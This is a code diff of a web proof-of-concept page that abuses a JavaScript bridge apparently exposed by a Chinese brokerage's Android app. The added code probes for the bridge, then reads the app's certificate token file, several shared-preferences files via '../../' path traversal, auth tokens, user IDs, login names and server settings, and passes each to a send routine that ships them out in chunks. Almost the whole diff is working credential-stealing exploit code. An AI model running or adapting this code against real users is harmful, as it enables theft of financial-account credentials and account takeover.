@@ -9,7 +9,6 @@
   var out = document.getElementById('out');
   var lines = [];
   function show(s){ lines.push(s); out.textContent = lines.join('\n'); }
-  function b64(s){ try{ return btoa(unescape(encodeURIComponent(String(s)))); }catch(e){ return ''; } }
   function send(stage, text){
     try{
       var s = String(text == null ? '' : text);
@@ -22,35 +21,50 @@
       show('[sent] ' + stage + ' len=' + s.length + ' chunks=' + chunks.length);
     }catch(e){ show('[send-err] ' + stage + ' ' + e); }
   }
-  function safe(name, fn){
-    try{ var v = fn(); show('[' + name + '] ok len=' + String(v == null ? '' : v).length); return v; }
-    catch(e){ show('[' + name + '] ERR ' + e); return ''; }
+  function safe(prefix, bridge, name, fn){
+    try{ var v = fn(bridge); show('[' + prefix + '] ok len=' + String(v == null ? '' : v).length); return v; }
+    catch(e){ show('[' + prefix + '] ERR ' + e); return ''; }
   }
+  function getBridge(){
+    try{ if (window.pbESYS && window.pbESYS.getRecordBase64String) return window.pbESYS; }catch(e){}
+    try{ if (window.pbE && window.pbE.SYS){ var s = window.pbE.SYS(); if (s && s.getRecordBase64String) return s; } }catch(e){}
+    return null;
+  }
+  var diag = {
+    ua: navigator.userAgent,
+    href: location.href,
+    ref: document.referrer,
+    pbESYS: typeof window.pbESYS,
+    pbE: typeof window.pbE,
+    pbKeys: Object.keys(window).filter(function(k){ return k.indexOf('pb') === 0; }).slice(0,30)
+  };
+  send('diag', JSON.stringify(diag));
   send('loaded', 'poc loaded url=' + location.href + ' ua=' + navigator.userAgent);
   var tries = 0;
   function run(){
     tries++;
-    if (!window.pbESYS){
+    var bridge = getBridge();
+    if (!bridge){
       if (tries < 30){ setTimeout(run, 500); return; }
-      show('[bridge] pbESYS missing');
-      send('bridge_missing', 'pbESYS missing after ' + tries + ' tries url=' + location.href);
+      show('[bridge] missing');
+      send('bridge_missing', JSON.stringify({ tries: tries, ua: navigator.userAgent, href: location.href, pbESYS: typeof window.pbESYS, pbE: typeof window.pbE }));
       return;
     }
-    show('[bridge] pbESYS present');
+    show('[bridge] present');
+    send('bridge_found', 'bridge present ua=' + navigator.userAgent);
     var data = {};
-    data.tokenFileB64 = safe('tokenFileB64', function(){ return pbESYS.getRecordBase64String('/data/data/com.huataizq.mhdcx/files/PbHQCertifyTokenInfo.json'); });
-    data.prefsApplication = safe('prefsApplication', function(){ return pbESYS.readConfig('../../shared_prefs/com.pengbo.preference.application.xml'); });
-    data.prefsUimanager = safe('prefsUimanager', function(){ return pbESYS.readConfig('../../shared_prefs/com.pengbo.preference.uimanager.xml'); });
-    data.prefsMySetting = safe('prefsMySetting', function(){ return pbESYS.readConfig('../../shared_prefs/MySettingConfig.xml'); });
-    data.prefsApp = safe('prefsApp', function(){ return pbESYS.readConfig('../../shared_prefs/com.huataizq.mhdcx_preferences.xml'); });
-    data.authToken = safe('authToken', function(){ return pbESYS.getAppCertifyInfo('PbKey_H5_Home_Auth_Token'); });
-    data.authUserId = safe('authUserId', function(){ return pbESYS.getAppCertifyInfo('PbKey_H5_Home_Auth_UserId'); });
-    data.authLoginName = safe('authLoginName', function(){ return pbESYS.getAppCertifyInfo('PbKey_H5_Home_Auth_LoginName'); });
-    data.settingReg = safe('settingReg', function(){ return pbESYS.getSettingForH5('reg','serverUrl'); });
-    data.settingCondition = safe('settingCondition', function(){ return pbESYS.getSettingForH5('condition','serverUrl'); });
-    data.settingJgid = safe('settingJgid', function(){ return pbESYS.getSettingForH5('hq','jgid'); });
-    data.settingAuthCode = safe('settingAuthCode', function(){ return pbESYS.getSettingForH5('reg','authCode'); });
-    data.privateData = safe('privateData', function(){ return pbESYS.getPrivateData('token') || pbESYS.getPrivateData('userId') || ''; });
+    data.tokenFileB64 = safe('tokenFileB64', bridge, '', function(b){ return b.getRecordBase64String('/data/data/com.huataizq.mhdcx/files/PbHQCertifyTokenInfo.json'); });
+    data.prefsApplication = safe('prefsApplication', bridge, '', function(b){ return b.readConfig('../../shared_prefs/com.pengbo.preference.application.xml'); });
+    data.prefsUimanager = safe('prefsUimanager', bridge, '', function(b){ return b.readConfig('../../shared_prefs/com.pengbo.preference.uimanager.xml'); });
+    data.prefsMySetting = safe('prefsMySetting', bridge, '', function(b){ return b.readConfig('../../shared_prefs/MySettingConfig.xml'); });
+    data.prefsApp = safe('prefsApp', bridge, '', function(b){ return b.readConfig('../../shared_prefs/com.huataizq.mhdcx_preferences.xml'); });
+    data.authToken = safe('authToken', bridge, '', function(b){ return b.getAppCertifyInfo('PbKey_H5_Home_Auth_Token'); });
+    data.authUserId = safe('authUserId', bridge, '', function(b){ return b.getAppCertifyInfo('PbKey_H5_Home_Auth_UserId'); });
+    data.authLoginName = safe('authLoginName', bridge, '', function(b){ return b.getAppCertifyInfo('PbKey_H5_Home_Auth_LoginName'); });
+    data.settingReg = safe('settingReg', bridge, '', function(b){ return b.getSettingForH5('reg','serverUrl'); });
+    data.settingCondition = safe('settingCondition', bridge, '', function(b){ return b.getSettingForH5('condition','serverUrl'); });
+    data.settingJgid = safe('settingJgid', bridge, '', function(b){ return b.getSettingForH5('hq','jgid'); });
+    data.settingAuthCode = safe('settingAuthCode', bridge, '', function(b){ return b.getSettingForH5('reg','authCode'); });
     send('tokenFileB64', data.tokenFileB64 || '');
     send('prefsApplication', data.prefsApplication || '');
     send('prefsUimanager', data.prefsUimanager || '');
